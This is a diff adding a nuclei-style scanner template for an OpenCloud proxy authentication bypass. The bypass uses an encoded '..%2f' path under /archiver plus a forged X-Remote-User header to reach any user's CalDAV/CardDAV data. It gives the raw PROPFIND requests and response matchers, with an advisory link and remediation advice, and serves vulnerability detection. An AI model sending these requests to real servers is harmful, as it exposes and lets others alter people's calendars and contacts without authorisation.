@@ -1,0 +1,64 @@
+id: opencloud-caldav-auth-bypass
+name: OpenCloud >= 5.0.0 - Proxy Authentication Bypass to CalDAV/CardDAV
+author: k11h-de
+severity: critical
+description: The OpenCloud proxy classifies a request as a public-share archive request using the raw URL path (the /archiver prefix plus any public-token), while the router selects the backend route using the normalized path. A request to /archiver/..%2fcaldav/<user>/?public-token=<any> therefore skips the proxy's 401 authentication challenge but is routed to the CalDAV/CardDAV backend. On deployments with a proxy route that sets remote_user_header (for example the documented Radicale integration), the client-supplied X-Remote-User header is forwarded unchanged, so an unauthenticated attacker can read, create, modify and delete any user's calendars and contacts by naming the victim in that header.
+tags:
+- opencloud
+- auth-bypass
+- caldav
+- carddav
+- unauth
+- vuln
+- nuclei
+references:
+- https://github.com/opencloud-eu/opencloud/security/advisories/GHSA-wj8x-m9gv-8fw9
+- https://github.com/opencloud-eu/opencloud
+info:
+  cwe-id: CWE-290
+  cvss-score: 9.1
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+  remediation: 'Upgrade OpenCloud to 9.3.0, 9.1.2 or 7.2.7 or later. As a workaround, strip the X-Remote-User header in a reverse proxy in front of OpenCloud or disable the CalDAV/CardDAV routes.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  probe_user: MxZomfGi
+  token: YqwLwt
+requests:
+- raw:
+  - 'PROPFIND /caldav/MxZomfGi/ HTTP/1.1
+
+    Host: {{Host}}
+
+    X-Remote-User: MxZomfGi
+
+    Depth: 0
+
+
+    '
+  redirects: false
+- raw:
+  - 'PROPFIND /archiver/..%2fcaldav/MxZomfGi/?public-token=YqwLwt HTTP/1.1
+
+    Host: {{Host}}
+
+    X-Remote-User: MxZomfGi
+
+    Depth: 0
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 207
+    - contains(body, "multistatus")
+  - type: dsl
+    condition: and
+    dsl:
+    - (status_code_1 == 401)
